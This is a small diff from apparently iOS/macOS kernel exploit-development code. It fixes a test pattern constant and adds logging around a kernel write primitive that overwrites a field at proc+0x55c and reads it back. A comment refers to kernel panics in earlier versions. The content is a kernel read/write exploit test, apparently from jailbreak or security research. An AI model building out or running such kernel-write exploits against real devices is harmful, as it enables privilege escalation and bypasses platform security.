@@ -1693,9 +1693,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t origVal = 0;
         memcpy(&origVal, origComm, sizeof(origVal));
 
-        const uint64_t heapPattern = UINT64_C(0xDEAD_F2B0_HEAP_7E57);
+        const uint64_t heapPattern = UINT64_C(0xDEADF2B04EA17E57);
         [self append:[NSString stringWithFormat:
             @"B1b HEAP_TEST addr=%#llx (proc+0x55c) orig=%#llx", commAddr, origVal]];
+        // Flush before heap write — if F2-B panics like max did in v36,
+        // the system log survives and we know exactly what was attempted.
+        NSLog(@"B1b HEAP_WRITE ABOUT TO FIRE addr=%#llx pattern=%#llx orig=%#llx",
+              commAddr, heapPattern, origVal);
+        fflush(stderr);
         int hw = krw_kwrite64_f2b(commAddr, heapPattern);
         uint64_t heapBack = 0;
         krw_kreadbuf(commAddr, &heapBack, sizeof(heapBack));
